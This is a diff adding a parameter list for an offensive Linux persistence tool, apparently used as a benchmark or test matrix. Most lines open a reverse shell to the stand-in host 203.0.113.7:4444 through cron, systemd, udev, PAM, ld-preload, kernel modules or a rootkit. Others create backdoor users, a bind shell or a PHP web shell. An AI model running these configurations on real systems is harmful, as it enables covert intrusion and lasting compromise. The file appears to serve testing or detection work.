@@ -1,0 +1,92 @@
+--alternatives	--default --ip 203.0.113.7 --port 4444
+--bash-completion	--default --ip 203.0.113.7 --port 4444
+--bash-env	--default --ip 203.0.113.7 --port 4444
+--auto-completion	--default --ip 203.0.113.7 --port 4444
+--at	--default --ip 203.0.113.7 --port 4444 --time "now + 1 hour"
+--audit	--default --ip 203.0.113.7 --port 4444
+--acpi	--default --ip 203.0.113.7 --port 4444
+--adduser-hook	--default --ip 203.0.113.7 --port 4444
+--authorized-keys	--default --key "$BENCH_KEY"
+--backdoor-system-user	--default --key "$BENCH_KEY"
+--backdoor-user	--username dev
+--bind-shell	--default --lolbin --nc --port 4444
+--ca-cert	--default --ip 203.0.113.7 --port 4444
+--cap	--default
+--create-user	--username benchuser --password 'Bench-123!'
+--core-pattern	--default --ip 203.0.113.7 --port 4444
+--cron	--default --ip 203.0.113.7 --port 4444
+--cups	--default --ip 203.0.113.7 --port 4444
+--dbus	--default --ip 203.0.113.7 --port 4444
+--dhcp	--default --ip 203.0.113.7 --port 4444
+--dpkg-hooks	--default --ip 203.0.113.7 --port 4444
+--ebpf	--default --ip 203.0.113.7 --port 4444
+--fail2ban	--default --ip 203.0.113.7 --port 4444
+--fstab	--default --ip 203.0.113.7 --port 4444
+--generator	--ip 203.0.113.7 --port 4444
+--git	--default --ip 203.0.113.7 --port 4444 --pager
+--gdb	--default --ip 203.0.113.7 --port 4444
+--graphical-session	--default --ip 203.0.113.7 --port 4444
+--grub	--default --ip 203.0.113.7 --port 4444
+--hwcaps	--default
+--ifupdown	--default --ip 203.0.113.7 --port 4444
+--initd	--default --ip 203.0.113.7 --port 4444
+--kernel-hook	--default --ip 203.0.113.7 --port 4444
+--inputrc	--default --ip 203.0.113.7 --port 4444
+--initramfs	--dracut --username benchinit --password 'Bench-123!' --snapshot yes
+--inetd	--default --ip 203.0.113.7 --port 4444
+--ld-audit	--default
+--ld-preload	--ip 203.0.113.7 --port 4444 --binary /usr/bin/whoami
+--less	--default --ip 203.0.113.7 --port 4444 --lessfilter
+--lkm	--default --ip 203.0.113.7 --port 4444
+--logrotate	--default --ip 203.0.113.7 --port 4444
+--modprobe	--default --ip 203.0.113.7 --port 4444
+--modprobe-sysctl	--default --ip 203.0.113.7 --port 4444
+--malicious-container	--default --ip 203.0.113.7 --port 4444
+--malicious-package	--ip 203.0.113.7 --port 4444 --dpkg
+--mail	--alias --default --ip 203.0.113.7 --port 4444
+--motd	--default --ip 203.0.113.7 --port 4444
+--needrestart	--default --ip 203.0.113.7 --port 4444
+--network-manager	--default --ip 203.0.113.7 --port 4444
+--nss	--default --ip 203.0.113.7 --port 4444
+--package-manager	--ip 203.0.113.7 --port 4444 --apt
+--pam	--module --password 'Bench-123!'
+--passwd-user	--default --username benchpw --password 'Bench-123!'
+--password-change	--username dev --password 'Bench-123!'
+--polkit	
+--python-pth	--default --ip 203.0.113.7 --port 4444 --pth
+--rc-local	--default --ip 203.0.113.7 --port 4444
+--reverse-shell	--ip 203.0.113.7 --port 4444 --mechanism bash
+--rsyslog	--default --ip 203.0.113.7 --port 4444
+--rootkit	--secret benchsecret --identifier benchrk
+--shell-profile	--default --ip 203.0.113.7 --port 4444
+--skel	--default --ip 203.0.113.7 --port 4444
+--snmp	--default --ip 203.0.113.7 --port 4444
+--shadow-suid	--default --ip 203.0.113.7 --port 4444
+--share	--fstab --default --ip 203.0.113.7 --port 4444
+--ssh-key	--default
+--ssh-config	--default --ip 203.0.113.7 --port 4444
+--sshd-opts	--default --ip 203.0.113.7 --port 4444
+--sshrc	--default --ip 203.0.113.7 --port 4444
+--sudo-plugin	--default
+--sudoers	--username dev
+--suid	--default
+--system-binary	--default --ip 203.0.113.7 --port 4444
+--systemd	--default --ip 203.0.113.7 --port 4444
+--systemd-dropin	--default --ip 203.0.113.7 --port 4444
+--systemd-path	--default --ip 203.0.113.7 --port 4444
+--system-sleep	--default --ip 203.0.113.7 --port 4444
+--systemd-shutdown	--default --ip 203.0.113.7 --port 4444
+--systemd-socket	--default --port 4444
+--tcp-wrappers	--default --ip 203.0.113.7 --port 4444
+--tmux	--default --ip 203.0.113.7 --port 4444
+--tmpfiles	--default --ip 203.0.113.7 --port 4444
+--udev	--default --ip 203.0.113.7 --port 4444 --systemd
+--user-env-generator	--default --ip 203.0.113.7 --port 4444
+--vim-plugin	--default --ip 203.0.113.7 --port 4444
+--web-shell	--port 8080 --language php --mechanism cmd
+--xdg	--default --ip 203.0.113.7 --port 4444
+--share	--samba --default --ip 203.0.113.7 --port 4444
+--udev	--default --ip 203.0.113.7 --port 4444 --cron
+--python-pth	--default --ip 203.0.113.7 --port 4444 --sitecustomize
+--git	--default --ip 203.0.113.7 --port 4444 --hook
+--pam	--pam-exec --log
